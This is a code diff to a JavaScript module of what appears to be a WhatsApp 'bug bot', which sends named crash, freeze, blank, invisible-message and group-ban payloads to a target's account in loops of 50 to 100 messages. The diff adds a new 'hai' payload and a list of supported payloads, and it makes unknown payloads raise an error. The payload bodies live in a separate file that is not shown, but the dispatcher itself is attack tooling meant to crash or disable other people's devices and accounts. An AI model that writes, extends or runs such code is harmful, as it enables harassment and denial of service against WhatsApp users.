@@ -2,8 +2,24 @@ const bugs = require('./bugs');
 const { sleep } = require('../utils/helper');
 const logger = require('../utils/logger');
 
+const SUPPORTED_PAYLOADS = [
+  'hai',
+  'crsh',
+  'invis',
+  'ban_group',
+  'bannido',
+  'freeze',
+  'delay',
+  'crash',
+  'blank',
+  'andro'
+];
+
 async function sendBugPayload(sock, bug, targetJid) {
   switch (bug) {
+    case "hai":
+      await bugs.sendHai(sock, targetJid);
+      break;
     case "crsh":
       for (let i = 0; i < 50; i++) {
         await bugs.crlNezFlow(sock, targetJid);
@@ -54,18 +70,19 @@ async function sendBugPayload(sock, bug, targetJid) {
       break;
    case "andro":
       for (let i = 0; i < 100; i++) {
-        await bugs.SelatanArea(targetJid);
+        await bugs.SelatanArea(sock, targetJid);
         await sleep(100);
       }
       break;
 
     default:
-      logger.warn('PAYLOAD', `Unknown payload requested: '${bug}'`);
-      break;
+      // Jangan diam-diam dianggap sukses: payload tak dikenal harus gagal jelas.
+      throw new Error(`Payload tidak dikenal: '${bug}'`);
   }
 }
 
 module.exports = {
   sendBugPayload,
+  SUPPORTED_PAYLOADS,
   ...bugs
 };
